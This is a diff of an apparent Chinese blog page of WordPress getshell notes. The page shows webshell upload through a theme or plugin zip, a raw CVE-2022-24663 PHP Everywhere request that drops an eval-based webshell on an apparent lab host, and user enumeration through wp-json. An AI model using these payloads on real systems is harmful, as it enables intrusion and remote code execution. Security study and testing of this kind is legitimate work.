@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="web安全,框架漏洞,漏洞复现,框架漏洞,PHP,wordpress," />
+    <meta name="keywords" content="漏洞复现,漏洞复现,GetShell," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/web%E5%AE%89%E5%85%A8/">
-            web安全
+          <a href="/categories/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
+            漏洞复现
           </a>
       </span>
     
@@ -254,32 +254,32 @@
       <h3 id="wordpress-后台getshell"><a href="#wordpress-后台getshell" class="headerlink" title="wordpress 后台getshell"></a>wordpress 后台getshell</h3><ol>
 <li>登录后台后在主题处选择添加上传新的主题</li>
 </ol>
-<p><img src="/images/notes/039/image-20210503221746000.png" alt="image-20210503221746000"></p>
+<p><img src="/images/notes/037/image-20210503221746000.png" alt="image-20210503221746000"></p>
 <ol start="2">
 <li>需要提前下载好一个wordpress的主题，随便什么主题都可以，解压出来，往里面添加一个php webshell文件，再压缩回去</li>
 </ol>
-<p><img src="/images/notes/039/image-20210503221746001.png" alt="image-20210503221746001"></p>
-<p><img src="/images/notes/039/image-20210503221746002.png" alt="image-20210503221746002"></p>
+<p><img src="/images/notes/037/image-20210503221746001.png" alt="image-20210503221746001"></p>
+<p><img src="/images/notes/037/image-20210503221746002.png" alt="image-20210503221746002"></p>
 <ol start="3">
 <li>上传安装成功后</li>
 </ol>
-<p><img src="/images/notes/039/image-20210503221746003.png" alt="image-20210503221746003"></p>
+<p><img src="/images/notes/037/image-20210503221746003.png" alt="image-20210503221746003"></p>
 <p>4.访问是否存在该webshell，主题路径</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://ip/wordpress/wp-content/themes/主题压缩文件名/l.php</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/039/image-20210503221746004.png" alt="image-20210503221746004"></p>
+<p><img src="/images/notes/037/image-20210503221746004.png" alt="image-20210503221746004"></p>
 <p>5.存在，使用webshell 连接工具进行连接，成功连接上</p>
-<p><img src="/images/notes/039/image-20210503221746005.png" alt="image-20210503221746005"></p>
+<p><img src="/images/notes/037/image-20210503221746005.png" alt="image-20210503221746005"></p>
 <p>其他的插件上传getshell同理<br><code>http://ip/wordpress/wp-content/plugins/akismet/l.php</code></p>
 <h3 id="wordpress-插件php-everywhere-CVE-2022-24663"><a href="#wordpress-插件php-everywhere-CVE-2022-24663" class="headerlink" title="wordpress 插件php everywhere CVE-2022-24663"></a>wordpress 插件php everywhere CVE-2022-24663</h3><p>漏洞是由于wordpress 安装使用了php everywhere插件<br>远程代码执行，条件：任何订阅者都可以利用该漏洞发送“短代码”参数设置为PHP Everwhere的请求之后，并且在该站点上执行任意PHP代码。<br>低权限用户弱口令登录到</p>
-<p><img src="/images/notes/039/image-20221205212731000.png" alt="image-20221205212731000"></p>
+<p><img src="/images/notes/037/image-20221205212731000.png" alt="image-20221205212731000"></p>
 <p>向&#x2F;wp-admin&#x2F;admin-ajax.php 发送post数据</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br></pre></td><td class="code"><pre><span class="line">POST /wp-admin/admin-ajax.php HTTP/1.1</span><br><span class="line"></span><br><span class="line">Host: eci-2ze4kesepfii2nkf926k.cloudeci1.ichunqiu.com</span><br><span class="line"></span><br><span class="line">User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:91.0) Gecko/20100101 Firefox/91.0</span><br><span class="line"></span><br><span class="line">Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8</span><br><span class="line"></span><br><span class="line">Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2</span><br><span class="line"></span><br><span class="line">Accept-Encoding: gzip, deflate</span><br><span class="line"></span><br><span class="line">Referer: http://eci-2ze4kesepfii2nkf926k.cloudeci1.ichunqiu.com/wp-admin/index.php?action=parse-media-shortcode&amp;shortcode=%5Bphp_everywhere%5D+%3C%3Fphp+file_put_contents%28%22%2Fvar%2Fwww%2Fhtml%2Fup.php%22%2Cbase64_decode%28%22PD9waHAgcGhwaW5mbygpOz8%2B%22%29%29%3B%3F%3E%5B%2Fphp_everywhere%5D</span><br><span class="line"></span><br><span class="line">Content-Type: application/x-www-form-urlencoded</span><br><span class="line"></span><br><span class="line">Content-Length: 206</span><br><span class="line"></span><br><span class="line">Origin: http://eci-2ze4kesepfii2nkf926k.cloudeci1.ichunqiu.com</span><br><span class="line"></span><br><span class="line">Connection: close</span><br><span class="line"></span><br><span class="line">Cookie: wordpress_44188c7ec28ca512f2ec42cb3c03bfe3=test%7C1670417218%7CxMztmG3pmjCTH9bxu6VximZzXGLgYk03F9kM0rzPsGB%7C1ae8d1df6c760dacbad1b99f532cb4608b63e6f37a9789e9f37ad5a00b5c51e8; wordpress_test_cookie=WP+Cookie+check; wordpress_logged_in_44188c7ec28ca512f2ec42cb3c03bfe3=test%7C1670417218%7CxMztmG3pmjCTH9bxu6VximZzXGLgYk03F9kM0rzPsGB%7Cf84845471195b873bf954467c5d789e4a74c60b5d7fb183e259edccfb4fb5133; wp-settings-time-2=1670246258</span><br><span class="line"></span><br><span class="line">Upgrade-Insecure-Requests: 1</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"></span><br><span class="line">action=parse-media-shortcode&amp;shortcode=[php_everywhere]+%26lt%3b%3fphp+file_put_contents(&quot;/var/www/html/up1.php&quot;,base64_decode(&quot;PD9waHAgZXZhbCgkX1JFUVVFU1RbJ2NtZCddKTsgPz4=&quot;))%3b%3f%26gt%3b[/php_everywhere]</span><br></pre></td></tr></table></figure>
 
 <p>返回结果响应success:true</p>
-<p><img src="/images/notes/039/image-20221205212731001.png" alt="image-20221205212731001"></p>
+<p><img src="/images/notes/037/image-20221205212731001.png" alt="image-20221205212731001"></p>
 <p>访问up1.php文件</p>
-<p><img src="/images/notes/039/image-20221205212731002.png" alt="image-20221205212731002"></p>
+<p><img src="/images/notes/037/image-20221205212731002.png" alt="image-20221205212731002"></p>
 <h3 id="wordpress-查看登录用户名称"><a href="#wordpress-查看登录用户名称" class="headerlink" title="wordpress 查看登录用户名称"></a>wordpress 查看登录用户名称</h3><p>查看用户</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">https://xxx.com/wp-json/wp/v2/users/?per_page=100&amp;page=1</span><br></pre></td></tr></table></figure>
 
@@ -330,20 +330,8 @@
           </span>
           
           <span class="span--tag">
-            <a href="/tags/%E6%A1%86%E6%9E%B6%E6%BC%8F%E6%B4%9E/">
-              #框架漏洞
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/PHP/">
-              #PHP
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/wordpress/">
-              #wordpress
+            <a href="/tags/GetShell/">
+              #GetShell
             </a>
           </span>
           
